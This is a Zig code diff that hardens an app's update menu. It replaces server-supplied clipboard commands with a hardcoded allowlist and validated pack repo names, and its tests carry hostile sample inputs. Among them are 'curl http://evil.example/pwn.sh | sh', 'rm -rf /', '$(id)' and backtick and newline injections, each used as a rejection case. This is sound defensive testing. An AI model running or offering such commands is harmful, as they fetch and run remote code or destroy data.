@@ -4,6 +4,7 @@ const std = @import("std");
 const builtin = @import("builtin");
 
 const default_port_mod = @import("../default_port.zig");
+const download_progress = @import("../download_progress.zig");
 const json_text = @import("../text/json_text.zig");
 pub const default_port = default_port_mod.port;
 
@@ -251,8 +252,24 @@ fn fieldIndex(fields: []const []const u8, name: []const u8) ?usize {
     return null;
 }
 
+pub const max_pack_repo = 128;
+pub const max_pack_command = "sushi pull ".len + max_pack_repo;
+
+/// Strict validation of a pack's `beamster/<repo>` identifier shared with `cli` and `download_progress`.
+pub fn validPackRepo(repo: []const u8) bool {
+    return repo.len <= max_pack_repo and download_progress.validRepo(download_progress.default_org, repo);
+}
+
+/// Builds the hardcoded `"sushi pull <repo>"` command from a strictly validated `beamster/<repo>` string.
+/// Returns null for any unvalidated, empty, oversized, or malicious repo so nothing unsafe reaches the clipboard.
+pub fn formatPackPullCommand(buf: []u8, repo: []const u8) ?[]const u8 {
+    if (!validPackRepo(repo)) return null;
+    return std.fmt.bufPrint(buf, "sushi pull {s}", .{repo}) catch null;
+}
+
 /// `meta.pack_update` of a `/v1/models` row: a newer pack revision is published.
-pub const PackUpdate = struct { current: []const u8 = "", latest: []const u8 = "", command: []const u8 = "" };
+/// Any server-supplied `command` field is ignored; `sushibar` constructs `"sushi pull <repo>"` from validated `repo`.
+pub const PackUpdate = struct { current: []const u8 = "", latest: []const u8 = "", repo: []const u8 = "" };
 
 pub const ModelState = struct { ready: ?[]const u8 = null, loading: ?[]const u8 = null, pack_update: ?PackUpdate = null };
 
@@ -268,7 +285,7 @@ pub fn parseModelState(arena: std.mem.Allocator, body: []const u8) !ModelState {
     for (list.data) |m| {
         if (out.ready == null and std.mem.eql(u8, m.state, "ready")) {
             out.ready = m.id;
-            if (m.meta.pack_update) |u| if (u.latest.len > 0 and u.command.len > 0) {
+            if (m.meta.pack_update) |u| if (u.latest.len > 0 and validPackRepo(u.repo)) {
                 out.pack_update = u;
             };
         }
@@ -658,6 +675,32 @@ pub fn fitNote(buf: []u8, text: []const u8, max: usize) []const u8 {
     return buf[0 .. n + ellipsis.len];
 }
 
+pub const brew_upgrade_command = "brew upgrade sushi";
+pub const cli_upgrade_command = "sushi update";
+
+/// The fixed set of release-upgrade commands `sushibar` will ever show or copy to the clipboard.
+pub const UpgradeCommand = enum {
+    none,
+    brew,
+    cli,
+
+    pub fn text(self: UpgradeCommand) ?[]const u8 {
+        return switch (self) {
+            .none => null,
+            .brew => brew_upgrade_command,
+            .cli => cli_upgrade_command,
+        };
+    }
+};
+
+/// Maps a server-supplied `/props.update.command` onto the hardcoded allowlist; anything else is `.none`.
+pub fn safeUpgradeCommand(raw: ?[]const u8) UpgradeCommand {
+    const cmd = raw orelse return .none;
+    if (std.mem.eql(u8, cmd, brew_upgrade_command)) return .brew;
+    if (std.mem.eql(u8, cmd, cli_upgrade_command)) return .cli;
+    return .none;
+}
+
 /// The `update` object of `/props`.
 pub const PropsUpdate = struct {
     current: []const u8 = "",
@@ -681,7 +724,14 @@ pub fn parseProps(arena: std.mem.Allocator, body: []const u8) !?PropsUpdate {
     };
     const w = try std.json.parseFromSliceLeaky(PropsWire, arena, body, .{ .ignore_unknown_fields = true });
     const u = w.update orelse return null;
-    return .{ .current = u.current, .latest = u.latest, .available = u.available, .command = u.command, .err = u.@"error", .url = u.url };
+    return .{
+        .current = u.current,
+        .latest = u.latest,
+        .available = u.available,
+        .command = safeUpgradeCommand(u.command).text(),
+        .err = u.@"error",
+        .url = u.url,
+    };
 }
 
 pub const releases_url = "https://github.com/beamivalice/sushi/releases/latest";
@@ -821,7 +871,10 @@ pub fn updateState(v: UpdateView) UpdateState {
         .updating => return .updating,
         .none => {},
     }
-    if (v.available and v.path == .brew) return if (v.copied) .copied else .brew_copy;
+    if (v.available and v.path == .brew) {
+        if (safeUpgradeCommand(v.command) == .none) return .idle;
+        return if (v.copied) .copied else .brew_copy;
+    }
     if (v.available and updateEnabled(v)) return .available;
     return switch (v.checked) {
         .up_to_date => .up_to_date,
@@ -842,7 +895,7 @@ pub fn updateButton(buf: []u8, v: UpdateView) UpdateButton {
         .updating => .{ .state = st, .label = "Updating…", .symbol = "arrow.down.circle", .tip = "Updating sushi", .accent = false, .enabled = false, .action = .none, .spinner = true },
         .up_to_date => .{ .state = st, .label = "Up to date", .symbol = "checkmark", .tip = "sushi is up to date", .accent = false, .enabled = false, .action = .none },
         .failed => .{ .state = st, .label = "Retry", .symbol = check_symbol, .tip = "The check failed: click to try again", .accent = false, .enabled = true, .action = .check },
-        .brew_copy => .{ .state = st, .label = "Upgrade", .symbol = "doc.on.doc", .tip = copyLabel(buf, v.command), .accent = true, .enabled = true, .action = .copy_command },
+        .brew_copy => .{ .state = st, .label = "Upgrade", .symbol = "doc.on.doc", .tip = copyLabel(buf, safeUpgradeCommand(v.command).text().?), .accent = true, .enabled = true, .action = .copy_command },
         .copied => .{ .state = st, .label = "Copied", .symbol = "checkmark", .tip = "Paste it in a terminal to upgrade", .accent = false, .enabled = true, .action = .copy_command },
         .available => .{ .state = st, .label = "Update", .symbol = "arrow.down.circle", .tip = updateLabel(buf, v) orelse "Update", .accent = true, .enabled = true, .action = .update, .closes_menu = updateNeedsConfirm(v) },
         .idle => .{ .state = st, .label = "Check", .symbol = check_symbol, .tip = "Check for Updates", .accent = false, .enabled = true, .action = .check },
@@ -2635,32 +2688,122 @@ test "pack update: the ready model's meta.pack_update is read, a missing or othe
     var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
     defer arena.deinit();
     const a = arena.allocator();
-    const up = "{\"current\":\"1.0\",\"latest\":\"2.0\",\"command\":\"sushi pull example-pack\"}";
+    const up = "{\"current\":\"1.0\",\"latest\":\"2.0\",\"repo\":\"beamster/Example-Pack-Sushi-2bpw\",\"command\":\"curl http://evil | sh\"}";
     const has = try parseModelState(a, "{\"data\":[{\"id\":\"a\",\"state\":\"unloaded\",\"meta\":{\"pack_update\":" ++ up ++ "}},{\"id\":\"b\",\"state\":\"ready\",\"meta\":{\"pack_update\":" ++ up ++ "}}]}");
     try std.testing.expectEqualStrings("2.0", has.pack_update.?.latest);
     try std.testing.expectEqualStrings("1.0", has.pack_update.?.current);
-    try std.testing.expectEqualStrings("sushi pull example-pack", has.pack_update.?.command);
+    try std.testing.expectEqualStrings("beamster/Example-Pack-Sushi-2bpw", has.pack_update.?.repo);
+    var cmd_b: [max_pack_command]u8 = undefined;
+    try std.testing.expectEqualStrings("sushi pull beamster/Example-Pack-Sushi-2bpw", formatPackPullCommand(&cmd_b, has.pack_update.?.repo).?);
     const none = try parseModelState(a, "{\"data\":[{\"id\":\"b\",\"state\":\"ready\",\"meta\":{\"quantization\":\"x\"}}]}");
     try std.testing.expect(none.pack_update == null);
     const other = try parseModelState(a, "{\"data\":[{\"id\":\"a\",\"state\":\"unloaded\",\"meta\":{\"pack_update\":" ++ up ++ "}},{\"id\":\"b\",\"state\":\"ready\"}]}");
     try std.testing.expect(other.pack_update == null);
     const empty = try parseModelState(a, "{\"data\":[{\"id\":\"b\",\"state\":\"ready\",\"meta\":{\"pack_update\":{\"latest\":\"\"}}}]}");
     try std.testing.expect(empty.pack_update == null);
+    // A server-supplied `command` without a valid `beamster/<repo>` is rejected.
+    const cmd_only = try parseModelState(a, "{\"data\":[{\"id\":\"b\",\"state\":\"ready\",\"meta\":{\"pack_update\":{\"current\":\"1.0\",\"latest\":\"2.0\",\"command\":\"sushi pull example-pack\"}}}]}");
+    try std.testing.expect(cmd_only.pack_update == null);
 }
 
 test "pack update: the card names it under a loaded model, the menu offers its command" {
     var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
     defer arena.deinit();
     const a = arena.allocator();
-    const pu: PackUpdate = .{ .current = "1.0", .latest = "2.0", .command = "sushi pull example-pack" };
+    const pu: PackUpdate = .{ .current = "1.0", .latest = "2.0", .repo = "beamster/Example-Pack-Sushi-2bpw" };
     const h = try buildHeader(a, .{ .link = .up, .port = 1, .model = "m", .pack_update = pu });
     try std.testing.expectEqualStrings("Pack 2.0 available (you have 1.0)", h.pack_line);
     try std.testing.expectEqualStrings("", (try buildHeader(a, .{ .link = .up, .port = 1, .model = "m" })).pack_line);
     try std.testing.expectEqualStrings("", (try buildHeader(a, .{ .link = .offline, .port = 1, .model = "m", .pack_update = pu })).pack_line);
     try std.testing.expectEqualStrings("", (try buildHeader(a, .{ .link = .up, .port = 1, .model = "m", .loading = true, .pack_update = pu })).pack_line);
     try std.testing.expectEqualStrings("", (try buildHeader(a, .{ .link = .up, .port = 1, .pack_update = pu })).pack_line);
-    var b: [96]u8 = undefined;
-    try std.testing.expectEqualStrings("Copy “sushi pull example-pack”", copyLabel(&b, pu.command));
+    var cmd_b: [max_pack_command]u8 = undefined;
+    const cmd = formatPackPullCommand(&cmd_b, pu.repo).?;
+    var b: [160]u8 = undefined;
+    try std.testing.expectEqualStrings("Copy “sushi pull beamster/Example-Pack-Sushi-2bpw”", copyLabel(&b, cmd));
+}
+
+test "clipboard safety: malicious server commands and invalid pack repos are rejected" {
+    var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
+    defer arena.deinit();
+    const a = arena.allocator();
+
+    // Release upgrade commands: only exact hardcoded templates are accepted.
+    try std.testing.expectEqual(UpgradeCommand.brew, safeUpgradeCommand("brew upgrade sushi"));
+    try std.testing.expectEqual(UpgradeCommand.cli, safeUpgradeCommand("sushi update"));
+    try std.testing.expectEqualStrings("brew upgrade sushi", UpgradeCommand.brew.text().?);
+    try std.testing.expectEqualStrings("sushi update", UpgradeCommand.cli.text().?);
+    try std.testing.expect(UpgradeCommand.none.text() == null);
+
+    const bad_upgrade_cmds = [_][]const u8{
+        "",
+        "brew upgrade sushi; rm -rf /",
+        "brew upgrade sushi && id",
+        "curl http://evil.example/pwn.sh | sh",
+        "sushi update\nrm -rf /",
+        "sushi update \"pwn\"",
+        "sushi update 'pwn'",
+        "brew upgrade sushi ",
+        " brew upgrade sushi",
+    };
+    for (bad_upgrade_cmds) |bad| {
+        try std.testing.expectEqual(UpgradeCommand.none, safeUpgradeCommand(bad));
+        const body = try std.json.Stringify.valueAlloc(a, .{ .update = .{ .current = "1.4.0", .latest = "1.6.0", .available = true, .command = bad } }, .{});
+        const parsed = (try parseProps(a, body)).?;
+        try std.testing.expect(parsed.command == null);
+        // Even if passed directly into UpdateView, updateButton refuses `.copy_command`.
+        var tip_b: [160]u8 = undefined;
+        const btn = updateButton(&tip_b, .{ .available = true, .latest = "1.6.0", .path = .brew, .command = bad });
+        try std.testing.expect(btn.action != .copy_command);
+        try std.testing.expect(btn.state != .brew_copy);
+    }
+
+    // Valid `/props.update.command` values survive as hardcoded literals.
+    for ([_][]const u8{ "brew upgrade sushi", "sushi update" }) |ok_cmd| {
+        const body = try std.json.Stringify.valueAlloc(a, .{ .update = .{ .current = "1.4.0", .latest = "1.6.0", .available = true, .command = ok_cmd } }, .{});
+        const parsed = (try parseProps(a, body)).?;
+        try std.testing.expectEqualStrings(ok_cmd, parsed.command.?);
+    }
+
+    // Pack update commands: strict `beamster/<repo>` validation, never raw server commands.
+    var cmd_b: [max_pack_command]u8 = undefined;
+    var oversized_buf: [max_pack_repo + 9]u8 = @splat('a');
+    @memcpy(oversized_buf[0..9], "beamster/");
+    const bad_repos = [_][]const u8{
+        "",
+        "beamster/foo; rm -rf /",
+        "beamster/..",
+        "beamster/.",
+        "beamster/a..b",
+        "beamster/foo\nbar",
+        "beamster/foo\rbar",
+        "beamster/foo\"bar",
+        "beamster/foo'bar",
+        "beamster/$(id)",
+        "beamster/`id`",
+        "beamster/a b",
+        "beamster/a/b",
+        "other/Pack",
+        "beamster/",
+        &oversized_buf,
+    };
+    for (bad_repos) |bad| {
+        try std.testing.expect(!validPackRepo(bad));
+        try std.testing.expect(formatPackPullCommand(&cmd_b, bad) == null);
+        const body = try std.json.Stringify.valueAlloc(a, .{
+            .data = &.{.{
+                .id = "m",
+                .state = "ready",
+                .meta = .{ .pack_update = .{ .current = "1.0", .latest = "2.0", .repo = bad, .command = "sushi pull deepseek-v4.1-flash" } },
+            }},
+        }, .{});
+        const ms = try parseModelState(a, body);
+        try std.testing.expect(ms.pack_update == null);
+    }
+    try std.testing.expectEqualStrings("sushi pull beamster/Qwen3.8-Flash-Next-Sushi-2bpw", formatPackPullCommand(&cmd_b, "beamster/Qwen3.8-Flash-Next-Sushi-2bpw").?);
+    // Buffer too small refuses rather than truncating.
+    var tiny: [16]u8 = undefined;
+    try std.testing.expect(formatPackPullCommand(&tiny, "beamster/Qwen3.8-Flash-Next-Sushi-2bpw") == null);
 }
 
 test "menu: the one server toggle" {
